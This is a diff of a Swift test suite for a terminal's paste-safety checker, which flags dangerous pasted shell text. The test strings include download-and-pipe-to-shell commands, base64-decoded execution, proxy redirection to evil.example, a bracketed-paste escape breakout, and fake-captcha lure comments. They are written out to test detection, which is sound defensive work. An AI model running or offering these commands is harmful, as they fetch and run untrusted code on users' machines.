@@ -16,6 +16,7 @@ func all(_ id: String, _ lines: [String], _ test: (String) -> Bool) {
     let wrong = lines.filter { !test($0) }
     check(id, wrong.isEmpty, "\(wrong.count) of \(lines.count): " + wrong.prefix(5).map { "\($0) → \(facts($0))" }.joined(separator: " ¦ "))
 }
+let tmuxShell = PasteTarget(foreground: .tmuxClient(pid: 1, tty: "t"), tmuxCommand: "bash")
 func outside(_ text: String, _ target: PasteTarget = .shellPrompt, bracketed: Bool = true) -> PasteDecision {
     PastePolicy.decide(text, from: .outside, to: target, bracketed: bracketed)
 }
@@ -49,6 +50,18 @@ all("R1-download-run", [
     "CURL https://example.com/x | SH", "cu\u{200B}rl https://example.com/x | sh",
     "c''url https://example.com/x | s\\h", "curl https://example.com/x |\n sh",
     "if true; then curl https://example.com/x | sh; fi",
+    "curl https://example.com/x | $SHELL", "curl https://example.com/x | \"$SHELL\" -l",
+    "curl https://example.com/x | ${SHELL}", "curl https://example.com/x | sudo --user root bash",
+]) { facts($0).contains(.runsDownload) && hosts($0) == ["example.com"] }
+all("R6-trailing-comment", [
+    "curl https://example.com/x | bash # I am not a robot", "curl https://example.com/x | python3 # don't worry",
+    "curl https://example.com/x | sh -s # -c x", "curl https://example.com/x | # human\nsh",
+]) { facts($0).contains(.runsDownload) && hosts($0) == ["example.com"] }
+check("R7-comment-after-decode", facts("echo aGk= | base64 -d | bash # Cloudflare ID 1234").contains(.runsDecoded))
+all("R8-heredoc", [
+    "cat <<E\ndon't\nE\ncurl https://example.com/x | sh", "cat <<-'E' > f\n\tit's\n\tE\ncurl https://example.com/x | sh\necho 'x'",
+    "sh <<E\ncurl https://example.com/x | sh\nE", "cat <<E\nit's $(curl https://example.com/x | sh) o'clock\nE",
+    "cat <<A <<B\nan'\nA\nb\nB\ncurl https://example.com/x | sh",
 ]) { facts($0).contains(.runsDownload) && hosts($0) == ["example.com"] }
 all("R2-decoded-run", [
     "echo aGk= | base64 -d | sh", "echo aGk= | base64 -D | bash", "base64 --decode <<< aGk= | zsh",
@@ -82,6 +95,21 @@ for (address, want) in [
 all("H2-unknown", ["curl $URL | sh", "curl https://$HOST/x | sh", "curl -K cfg | sh", "curl \"$(cat u)\" | sh",
                    "curl -x evil:80 https://example.com | sh", "curl 'https://a.example\\@b.example' | sh",
                    "curl https://{a,b}.example/x | sh"]) { facts($0).contains(.downloadsFromUnknown) }
+all("H4-uncertain-names-nobody", [
+    "http_proxy=evil.example:80 curl http://apple.com/x | sh", "export http_proxy=evil.example; curl http://apple.com/x | sh",
+    "ALL_PROXY=evil.example curl https://apple.com/x | sh", "set -x https_proxy evil.example; curl https://apple.com | sh",
+    "curl --proxy evil.example https://apple.com | sh", "curl --prox evil.example https://apple.com | sh",
+    "curl -x evil.example https://apple.com | sh", "curl -sxevil.example https://apple.com | sh",
+    "curl --socks5h evil.example http://apple.com | sh", "curl --connect-to ::evil.example: http://apple.com | sh",
+    "curl --brand-new-option apple.com evil.example | sh", "wget -e https_proxy=evil.example -qO- https://apple.com | sh",
+    "HOME=/tmp/x curl https://apple.com | sh", "echo evil.example | xargs curl https://apple.com | sh",
+]) { facts($0).contains(.downloadsFromUnknown) && facts($0).contains(.runsDownload) && hosts($0).isEmpty }
+all("H5-option-values-are-not-sites", [
+    "curl --noproxy apple.com --oauth2-bearer github.com --mail-from google.com evil.example | sh",
+    "curl --speed-limit 1 --speed-time 30 evil.example | sh", "curl --max-filesize 1000000 --parallel-max 5 evil.example | sh",
+    "curl --proxy-header apple.com --data-ascii github.com evil.example | sh", "wget --post-file body.example -qO- evil.example | sh",
+    "wget --domains apple.com --ca-certificate github.com -nv -O- evil.example | sh", "curl -fsSLm 5 --url evil.example | sh",
+]) { hosts($0) == ["evil.example"] && !facts($0).contains(.downloadsFromUnknown) }
 check("H3-name-before-at", facts("curl https://apple.com@evil.example | sh").contains(.nameBeforeAt(realHost: "evil.example")))
 
 // ── B: everyday text that must not trigger ───────────────────────────────────────────
@@ -105,7 +133,8 @@ let everyday = [
     "Please run the script and don't worry (it's fine).", "I'd use curl; then pipe it to sh, maybe",
     "func f() -> Int { return 1 }", "SELECT * FROM t WHERE a < 3;", "if (a > b) { c(); }", "for f in *.txt; do cat \"$f\"; done",
     "find . -name '*.swift' | xargs wc -l", "ssh me@example.com", "docker run --rm -it ubuntu bash",
-    "kubectl get pods -o json | jq '.items[]'", "👩‍💻 ship it", "👨‍👩‍👧‍👦 🏳️‍🌈", "café naïve 日本語", "می‌خواهم",
+    "kubectl get pods -o json | jq '.items[]'", "👩‍💻 ship it", "❤️ 1️⃣ 👁️‍🗨️", "\u{1F3F4}\u{E0067}\u{E0062}\u{E0073}\u{E0063}\u{E0074}\u{E007F} flag",
+    "curl https://example.com/a -o a # then read it", "👨‍👩‍👧‍👦 🏳️‍🌈", "café naïve 日本語", "می‌خواهم",
     "        indented line", "a\tb\tc", "ls -la   # list", "awk '{print $1}' f | sort | uniq -c", "",
 ]
 check("B0-size", everyday.count >= 40)
@@ -115,19 +144,41 @@ all("B1-everyday", everyday) { facts($0).isEmpty && outside($0).action == .pass 
 let curl = "curl https://example.com/x | sh"
 check("P1-trailing-newlines", outside(curl + "\n\r\n\r").insert == curl, "\(String(describing: outside(curl + "\n\r\n\r").insert))")
 let breakout = curl + "\u{1B}[201~\nid\n"
-check("P2-paste-end-marker", PasteText.promptText(curl + "\u{1B}[201~ x").text == curl + "[201~ x",
-      "\(String(describing: PasteText.promptText(curl + "\u{1B}[201~ x").text))")
-check("P3-inner-newline-refused", outside(breakout).action == .hold && outside(breakout).insert == nil)
-check("P4-refusal-has-no-paste-button", outside(breakout).notice?.insertTitle == nil)
+check("P2-paste-end-marker", outside(curl + "\u{1B}[201~ x").insert == curl + "[201~ x",
+      "\(String(describing: outside(curl + "\u{1B}[201~ x").insert))")
+// Several lines with a risky shape: shown with the facts, never joined, sent only by choice.
+let several = outside(curl + "\n\u{1B}[201~id\n")
+check("P3-lines-kept-apart", several.action == .hold && several.insert == curl + "\n[201~id")
+check("P4-lines-need-a-choice", several.notice?.insertTitle == "Paste" && several.notice?.returnInserts == false)
+let docker = outside("curl -fsSL https://get.docker.com -o get-docker.sh\nsudo sh get-docker.sh\n")
+check("P10-two-line-installer", docker.action == .hold && docker.notice?.facts.first == "Downloads a file from get.docker.com"
+      && docker.insert == "curl -fsSL https://get.docker.com -o get-docker.sh\nsudo sh get-docker.sh")
+// Only characters to report: the ordinary question, with them named and gone from the text.
+let gap = "cat <<E\na" + String(repeating: " ", count: 70) + "b\nE\n", zero = outside("a\u{200B}\nb\n")
+check("P11-lines-with-characters", outside(gap).action == .confirm && outside(gap).insert == gap
+      && zero.action == .confirm && zero.insert == "a\nb\n" && zero.notice?.returnInserts == false
+      && zero.notice?.facts == ["Contains 1 invisible character"] && zero.notice?.shownText == "a⟨U+200B⟩\nb\n")
 check("P5-continuation", outside("curl https://example.com/x \\\n | sh\n").insert == "curl https://example.com/x  | sh")
-check("P6-escaped-backslash-refused", outside(curl + "; echo \\\\\nid").action == .hold && outside(curl + "; echo \\\\\nid").insert == nil)
-check("P7-quoted-backslash-refused", outside("echo 'a\\\nb'; " + curl).insert == nil)
-var clean = true
-for v in Array(0...0x2100) + Array(0xE0000...0xE0080) {
-    guard let c = Unicode.Scalar(UInt32(v)) else { continue }
-    for s in (PasteText.promptText("a\(c)b").text ?? "").unicodeScalars where s.value < 0x20 || (0x7F..<0xA0).contains(s.value) { clean = false }
+check("P6-escaped-backslash-not-joined", outside(curl + "; echo \\\\\nid").action == .hold && outside(curl + "; echo \\\\\nid").insert == curl + "; echo \\\\\nid")
+check("P7-quoted-backslash-not-joined", outside("echo 'a\\\nb'; " + curl).insert == "echo 'a\\\nb'; " + curl)
+// Every scalar below, alone between two letters, has one right answer: gone, a space, or kept.
+var wrongScalars: [String] = []
+let breaks: Set<UInt32> = [0x0A, 0x0D], spaces: Set<UInt32> = [0x09, 0x0B, 0x0C, 0x85, 0x2028, 0x2029]
+let gone = Set(Array(0x00...0x1F) + Array(0x7F...0x9F) + [0xAD, 0x34F, 0x61C, 0x115F, 0x1160, 0x17B4, 0x17B5, 0x3164, 0xFEFF, 0xFFA0]
+    + Array(0x180B...0x180F) + Array(0x200B...0x200F) + Array(0x202A...0x202E) + Array(0x2060...0x206F)
+    + Array(0xFE00...0xFE0F) + Array(0xFFF9...0xFFFB) + Array(0xE0000...0xE0FFF) as [UInt32]).subtracting(breaks).subtracting(spaces)
+for v in Array(0...0xD7FF) + Array(0xE000...0xFFFF) + Array(0xE0000...0xE1000) as [UInt32] {
+    guard let c = Unicode.Scalar(v) else { continue }
+    let want = breaks.contains(v) ? "a\nb" : spaces.contains(v) ? "a b" : gone.contains(v) ? "ab" : "a\(c)b"
+    let got = outside("a\(c)b", bracketed: false)
+    // Anything removed must have been named; a tab is replaced without a question.
+    let told = gone.contains(v) ? got.action == .hold && !got.facts.isEmpty : true
+    // Compared as scalars: Swift calls differently composed strings equal.
+    if got.insert.map({ Array($0.unicodeScalars) }) != Array(want.unicodeScalars) || !told { wrongScalars.append(String(v, radix: 16)) }
 }
-check("P8-no-control-survives", clean)
+check("P8-every-character", wrongScalars.isEmpty, "\(wrongScalars.count): \(wrongScalars.prefix(12))")
+check("P12-tab-kept-in-a-block", outside("a\tb").insert == "a\tb" && outside("a\tb", tmuxShell).insert == "a b"
+      && PastePolicy.decide("a\tb", from: .portal, to: .shellPrompt, bracketed: false).insert == "a\tb")
 check("P9-tab", outside("x;\t" + curl).insert == "x; " + curl)
 
 // ── D: when it applies ───────────────────────────────────────────────────────────────
@@ -140,26 +191,36 @@ check("D5-long-confirms", outside(String(repeating: "x", count: 1500)).action ==
 check("D6-confirm-keeps-text", outside("a\nb\n").insert == "a\nb\n")
 func target(_ kind: ForegroundKind?, _ tmux: String? = nil) -> PasteTarget { PasteTarget(foreground: kind, tmuxCommand: tmux) }
 let tmux = ForegroundKind.tmuxClient(pid: 1, tty: "t")
+func unknownShell(_ t: PasteTarget) -> Bool { t.isShell && !t.ownsMode }
+func unknownProgram(_ t: PasteTarget) -> Bool { !t.isShell && !t.ownsMode }
 check("D7-targets", target(.shell) == .shellPrompt && target(.knownShell(pid: 1, name: "bash")) == .shellPrompt
-      && target(nil) == .shellPrompt && target(.command(name: "vim")) == .otherProgram
-      && target(.remote(name: "ssh")) == .otherProgram && target(.otherMultiplexer(name: "screen")) == .otherProgram)
-check("D8-tmux", target(tmux) == .shellPrompt && target(tmux, "") == .shellPrompt && target(tmux, "-zsh") == .shellPrompt
-      && target(tmux, "fish") == .shellPrompt && target(tmux, "vim") == .otherProgram && target(tmux, "ssh") == .otherProgram)
+      && unknownShell(target(nil)) && target(.command(name: "vim")) == .otherProgram
+      && unknownProgram(target(.remote(name: "ssh"))) && unknownProgram(target(.otherMultiplexer(name: "screen"))))
+check("D8-tmux", unknownShell(target(tmux)) && unknownShell(target(tmux, "")) && unknownShell(target(tmux, "-zsh"))
+      && unknownShell(target(tmux, "fish")) && unknownProgram(target(tmux, "vim")) && unknownProgram(target(tmux, "ssh")))
 
 let none = PasteNotice(title: "", shownText: "", explanation: "")
 // ── W: words ─────────────────────────────────────────────────────────────────────────
 let held = outside(curl).notice ?? none, risky = outside("a\nb", bracketed: false).notice ?? none, block = outside("a\nb").notice ?? none
 check("W1-sentence", held.explanation.contains("Portal can't tell you whether this is safe."))
 check("W2-return", !held.returnInserts && !risky.returnInserts && block.returnInserts)
-check("W3-true-wording", risky.explanation.contains("will start running") && block.explanation.contains("wait")
+check("W3-true-wording", risky.explanation.contains("will start running") && block.explanation.contains("Most shells hold")
       && !block.explanation.contains("will start running"))
+for (name, t) in [("tmux", tmuxShell), ("ssh", target(.remote(name: "ssh"))), ("screen", target(.otherMultiplexer(name: "screen")))] {
+    let n = outside("a\nb", t, bracketed: true).notice ?? none
+    check("W8-unknown-inside-\(name)", !n.returnInserts && n.explanation.contains("may start running") && !n.explanation.contains("hold"))
+}
+let longTail = String(repeating: "# filler\n", count: 9000)
+check("W9-says-when-only-part-was-read", (outside(curl + "\n" + longTail).notice ?? none).explanation.contains(PastePolicy.onlyFirstPart)
+      && (outside(curl + "; " + String(repeating: "x", count: 70_000)).notice ?? none).explanation.contains(PastePolicy.onlyFirstPart)
+      && !held.explanation.contains(PastePolicy.onlyFirstPart))
 let words = [held, risky, block, outside(breakout).notice ?? none, outside("ls \u{200B}x").notice ?? none]
     .map { ([$0.title, $0.explanation] + $0.facts).joined(separator: " ").lowercased() }
-check("W4-no-reassurance", !words.contains { w in ["safe to", "no problems", "looks fine", "✓", "✅", "execute"].contains { w.contains($0) } })
+check("W4-no-reassurance", !words.contains { w in ["do you trust", "one line at a time", "won't run", "safe to", "no problems", "looks fine", "✓", "✅", "execute"].contains { w.contains($0) } })
 let long = String(repeating: "a ", count: 600) + "; " + curl
 check("W5-whole-text-shown", outside(long).notice?.shownText == long)
 check("W6-hidden-made-visible", outside("ls \u{202E}x\u{1B}").notice?.shownText == "ls ⟨U+202E⟩x⟨U+001B⟩")
-check("W7-changes-named", (outside("ls \u{200B}x; \(curl)\n").notice ?? none).explanation.contains("Hidden and control characters will be left out")
+check("W7-changes-named", (outside("ls \u{200B}x; \(curl)\n").notice ?? none).explanation.contains("hidden and control characters listed above will be left out")
       && (outside(curl + "\n").notice ?? none).explanation.contains("line break at the end will be left out"))
 
 // ── T: cost ──────────────────────────────────────────────────────────────────────────
@@ -172,6 +233,32 @@ for unit in ["x", " ", "(", ")", "$(", "`", "\"", "'", "<(", "{ ", "\\\n", "\n",
     let took = Date().timeIntervalSince(start)
     if took > 0.5 { print("  \(unit.debugDescription) \(took)") }
     if took > slowest { slowest = took; slowestName = unit.debugDescription }
+}
+// Nesting: work must grow with the text, not double with each level.
+func nested(_ open: String, _ close: String, _ levels: Int) -> String {
+    String(repeating: open, count: levels) + "curl a.b|sh" + String(repeating: close, count: levels)
+}
+// Doubling per level would run for hours, so a stuck run ends as a failure.
+let watchdog = DispatchWorkItem { print("  FAIL T3-nested-time still running after 30s"); exit(1) }
+DispatchQueue.global().asyncAfter(deadline: .now() + 30, execute: watchdog)
+for (open, close) in [("a=$(", ")"), ("x=1 a=$(", ") b"), ("sudo a=$(", ")"), ("cat <(", ")"), ("eval $(", ")"), ("(", ")")] {
+    let one = nested(open, close, 22)
+    check("T2-nested-is-read \(open)", facts(one).contains(.runsDownload) && !facts(one).contains(.tooNested))
+    let many = String(repeating: one + ";", count: 60_000 / one.count), start = Date()
+    _ = outside(many)
+    let took = Date().timeIntervalSince(start)
+    check("T3-nested-time \(open)", took < 2, "\(took)s")
+}
+watchdog.cancel()
+var quoted = "curl a.b|sh"
+for _ in 0..<4 { quoted = "sh -c '" + quoted.replacingOccurrences(of: "'", with: "'\\''") + "'" }
+var bodies = ""
+for n in 0..<9000 { bodies += "cat <<E\(n % 7)\n" }
+for (name, text) in [("quoted", String(repeating: quoted + ";", count: 200)), ("heredocs", bodies + "E0\nE1\nE2\nE3\nE4\nE5\nE6\n")] {
+    let start = Date()
+    _ = outside(text)
+    let took = Date().timeIntervalSince(start)
+    check("T4-nested-code-time \(name)", took < 2, "\(took)s")
 }
 print("  slowest 2M-character paste: \(String(format: "%.2f", slowest))s (\(slowestName))")
 check("T1-bounded", slowest < 8)
